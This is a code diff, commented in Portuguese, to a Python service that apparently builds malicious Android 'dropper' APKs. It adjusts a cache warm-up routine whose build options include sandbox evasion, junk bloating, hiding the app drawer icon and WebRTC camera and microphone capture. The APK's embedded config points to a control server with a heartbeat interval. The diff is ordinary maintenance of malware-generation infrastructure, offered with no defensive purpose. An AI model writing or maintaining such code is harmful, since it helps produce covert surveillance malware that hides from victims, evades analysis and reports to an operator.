@@ -8807,9 +8807,12 @@ def _warm_dropper_cache():
         # request.host_url chega http (LB termina TLS) — warm usa o mesmo prefixo
         # senao a chave estrutural nunca bate com a do build real
         host = os.environ.get('GANGSTAR_PUBLIC_URL', 'http://byp8088--gangstar-bypass--klnb722fkwmx.code.run')
+        # webrtc_camera/microphone False: o index.html nao tem mais os inputs
+        # webrtcCamera/webrtcMicrophone, entao getApkInterfaceConfig() sempre
+        # envia false — True aqui fazia a chave do warm nunca bater com a do painel
         struct = {"permission_type": "battery", "interface_style": "default",
                   "hide_drawer": False, "sandbox_evasion": False, "junk_bloating": False,
-                  "webrtc_enabled": False, "webrtc_camera": True, "webrtc_microphone": True,
+                  "webrtc_enabled": False, "webrtc_camera": False, "webrtc_microphone": False,
                   "redirect_url": "", "title_size": "24"}
         try:
             _h = hashlib.sha256()
@@ -8833,6 +8836,11 @@ def _warm_dropper_cache():
         if os.path.exists(cached):
             print(f"[warm] cache {key} ja existe")
             return
+        # 0.1 CPU: nao sobe uma 2a JVM se um build real ja entrou no boot
+        time.sleep(45)
+        if any(isinstance(v, dict) and v.get("progress", 100) < 100 and not v.get("error") for v in BUILD_STATUS.values()):
+            print(f"[warm] build em andamento, adiando warm para o proximo boot")
+            return
         work = os.path.join(app.config['UPLOAD_FOLDER'], f".warm_{key}")
         if os.path.isdir(work):
             shutil.rmtree(work, ignore_errors=True)
@@ -8845,8 +8853,8 @@ def _warm_dropper_cache():
         try:
             with open(os.path.join(work, "assets/server_config.json"), 'w', encoding='utf-8') as f:
                 json.dump({"server_url": host, "owner_username": "admin", "enabled": True,
-                           "heartbeat_interval": 10, "webrtc_camera": True,
-                           "webrtc_microphone": True}, f, indent=2)
+                           "heartbeat_interval": 10, "webrtc_camera": False,
+                           "webrtc_microphone": False}, f, indent=2)
         except Exception:
             pass
         os.makedirs(cache_dir, exist_ok=True)
